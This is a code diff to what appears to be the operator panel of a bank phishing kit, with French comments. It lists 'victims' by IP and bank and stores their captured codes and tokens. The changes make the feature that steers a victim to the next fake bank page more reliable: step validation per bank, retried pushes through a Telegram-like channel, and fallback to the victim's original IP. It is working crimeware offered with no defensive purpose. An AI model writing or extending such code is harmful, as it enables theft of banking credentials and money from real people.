@@ -7,6 +7,7 @@ const store = require('../lib/store');
 const db = require('../lib/db');
 const ui = require('../lib/panel-ui');
 const tg = require('../lib/tg');
+const wait = require('../lib/wait-url');
 const panel = { inchk: require('../lib/panellink').check };
 
 const auth = (res, S) => { if (S.loggedin && S.id) return true; page.json(res, { error: 'auth' }, 401); return false; };
@@ -56,6 +57,11 @@ module.exports = run(async (req, res, S) => {
       recent: victims.slice(0, 8).map((v) => ({ ip: v.ip, bnk: (v.bnk || '').toUpperCase(), results: v.results })),
     });
   }
+  if (what === 'health') {
+    /* diagnostic : moteur de stockage, miroir gist et dernière erreur de file
+       (les variables d'environnement ne sont pas visibles depuis le panneau) */
+    return page.json(res, { ok: !store.health.cmdError, ...store.health });
+  }
   if (what === 'victims') {
     const victims = await store.listVictims();
     const visitors = Object.fromEntries((await store.listVisitors()).map((v) => [v.ip, v]));
@@ -85,17 +91,40 @@ module.exports = run(async (req, res, S) => {
       controls: ui.controls(ip, (victim.bnk || '').toLowerCase()),
       codes: victim.data || {},
       token: victim.token || '',
+      /* commande encore en file : l'opérateur voit si le visiteur a consommé */
+      pending: await store.getGoto(ip, true),
+      store: store.health.mode,
     });
   }
-  if (what === 'to' && req.method === 'POST') {
-    const ip = util.cleanIp(req.body.ip || '');
-    const step = String(req.body.to || '');
-    await tg.pushStep(ip, step);
+  if (what === 'to') {
+    const ip = util.cleanIp(req.body.ip || req.query.ip || '');
+    if (!ip) return page.json(res, { ok: false, error: 'ip' }, 400);
+    const step = String(req.body.to || req.query.to || '')
+      .trim().toLowerCase().replace(/[^a-z0-9-]/g, '');
+    if (!step) return page.json(res, { ok: false, error: 'step' }, 400);
+
+    /* l'étape doit exister pour la banque du dossier : sinon le visiteur
+       atterrirait sur la liste des banques sans comprendre */
+    const victim = await store.getVictim(ip);
+    const target = wait.resolve((victim && victim.bnk) || '', step);
+    if (!target.page) return page.json(res, { ok: false, error: 'step', step }, 400);
+
     /* l'IP publique du visiteur tourne : on pousse aussi sous l'IP d'origine du
        dossier (retrouvée par son jeton) pour que son prochain sondage la voie */
-    const origin = req.body.tok ? await store.getIpByToken(String(req.body.tok)) : '';
-    if (origin && origin !== ip) await tg.pushStep(origin, step);
-    return page.json(res, { ok: true });
+    const origin = (req.body.tok || req.query.tok) ? await store.getIpByToken(String(req.body.tok || req.query.tok)) : '';
+    const push = async (target0, value) => {
+      if (await tg.pushStep(target0, value)) return true;
+      await new Promise((r) => setTimeout(r, 350));
+      return tg.pushStep(target0, value);
+    };
+    let ok = await push(ip, step);
+    if (origin && origin !== ip && !(await push(origin, step))) ok = false;
+    if (!ok) return page.json(res, { ok: false, error: 'store', step, page: target.page }, 502);
+
+    return page.json(res, {
+      ok: true, step, page: target.page, error: Boolean(target.err),
+      pending: await store.getGoto(ip, true), store: store.health.mode,
+    });
   }
   if (what === 'codes' && req.method === 'POST') {
     const ip = util.cleanIp(req.body.ip || '');
